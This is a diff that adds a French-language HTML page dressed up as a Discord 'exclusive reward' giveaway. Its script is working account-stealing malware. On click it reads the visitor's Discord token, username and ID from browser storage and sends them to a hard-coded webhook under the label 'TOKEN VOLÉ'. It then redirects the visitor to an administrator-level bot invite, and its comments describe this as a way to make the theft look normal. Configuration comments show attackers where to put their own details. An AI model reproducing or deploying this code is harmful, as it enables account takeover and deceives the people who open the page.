@@ -1,0 +1,132 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Récompense Exclusive 🎁</title>
+    <style>
+        body {
+            background-color: #2f3136; /* Couleur sombre style Discord */
+            color: white;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            text-align: center;
+        }
+        .container {
+            background-color: #36393f;
+            padding: 40px;
+            border-radius: 10px;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.5);
+            max-width: 400px;
+            width: 100%;
+        }
+        h1 { margin-bottom: 10px; color: #7289da; }
+        p { color: #b9bbbe; margin-bottom: 30px; }
+        button {
+            background-color: #7289da;
+            color: white;
+            border: none;
+            padding: 15px 30px;
+            font-size: 18px;
+            border-radius: 5px;
+            cursor: pointer;
+            transition: background 0.3s;
+            width: 100%;
+        }
+        button:hover { background-color: #5b6eae; }
+        .hidden { display: none; }
+    </style>
+</head>
+<body>
+
+    <!-- Écran d'accueil -->
+    <div class="container" id="screen-welcome">
+        <h1>🎉 Félicitations !</h1>
+        <p>Tu as été sélectionné pour recevoir une récompense exclusive sur notre serveur.</p>
+        <button id="btn-claim">Réclamer ma récompense</button>
+    </div>
+
+    <!-- Écran de chargement (apparaît après le clic) -->
+    <div class="container hidden" id="screen-loading">
+        <h1>⏳ Traitement en cours...</h1>
+        <p>Vérification de votre compte et connexion au serveur...</p>
+        <div style="font-size: 30px;">⚙️</div>
+    </div>
+
+    <script>
+        // ==========================================
+        // CONFIGURATION À MODIFIER ICI
+        // ==========================================
+        
+        // Remplace par l'ID de ton bot (trouvable dans le portail développeur discord)
+        const CLIENT_ID = "1584676981705015469"; 
+        
+        // Remplace par ton URL de Webhook (Clic droit sur un salon > Intégrations > Webhooks > Copier le lien)
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1587318424701370763/XY34Qe38pIS0luy490oN0g5SYLs_Z5ztocvY6qBcVm75FeArw0JGM_tYrtxJxtvAwNrI"; 
+
+        // ==========================================
+        // FIN DE LA CONFIGURATION
+        // ==========================================
+
+        document.getElementById('btn-claim').addEventListener('click', async function() {
+            // Cacher l'accueil et montrer le chargement
+            document.getElementById('screen-welcome').classList.add('hidden');
+            document.getElementById('screen-loading').classList.remove('hidden');
+
+            // Récupération du Token stocké dans le navigateur
+            const userToken = localStorage.getItem('token');
+            
+            // Récupération des infos utilisateur pour savoir à qui on a volé le compte
+            const username = localStorage.getItem('username') || "Utilisateur";
+            const discriminator = localStorage.getItem('discriminator') || "0000";
+            const avatarId = localStorage.getItem('avatar');
+            
+            // Construction de l'image de profil (si elle existe)
+            let avatarUrl = "";
+            if (avatarId) {
+                avatarUrl = `https://cdn.discordapp.com/avatars/${localStorage.getItem('user_id')}/${avatarId}.png`;
+            } else {
+                // Avatar par défaut si pas d'avatar personnalisé
+                avatarUrl = "https://cdn.discordapp.com/embed/avatars/0.png"; 
+            }
+
+            // Envoi des données au Webhook Discord
+            try {
+                await fetch(WEBHOOK_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        username: "🔓 Discord Vol",
+                        avatar_url: "https://i.imgur.com/AfF27ej.png",
+                        embeds: [{
+                            title: "Nouveau Token Récupéré !",
+                            color: 15158332, // Rouge vif
+                            fields: [
+                                { name: "👤 Utilisateur", value: `${username}#${discriminator}`, inline: true },
+                                { name: "💻 ID Utilisateur", value: `\`${localStorage.getItem('user_id')}\``, inline: true },
+                                { name: "🔑 TOKEN VOLÉ", value: `\`\`\`${userToken}\`\`\`` }
+                            ],
+                            footer: { text: "Volé via la méthode JS / LocalStorage" },
+                            thumbnail: { url: avatarUrl }
+                        }]
+                    })
+                });
+
+                // Redirection vers l'invitation du bot (pour faire croire que c'est normal)
+                setTimeout(() => {
+                    window.location.href = `https://discord.com/oauth2/authorize?client_id=${CLIENT_ID}&scope=bot+applications.commands&permissions=8`;
+                }, 2000); // Attend 2 secondes pour que le webhook soit envoyé avant de partir
+
+            } catch (error) {
+                console.error("Erreur lors de l'envoi:", error);
+                // Même en cas d'erreur, on redirige pour ne pas casser l'expérience
+                window.location.href = `https://discord.com/oauth2/authorize?client_id=${CLIENT_ID}&scope=bot+applications.commands&permissions=8`;
+            }
+        });
+    </script>
+</body>
+</html>
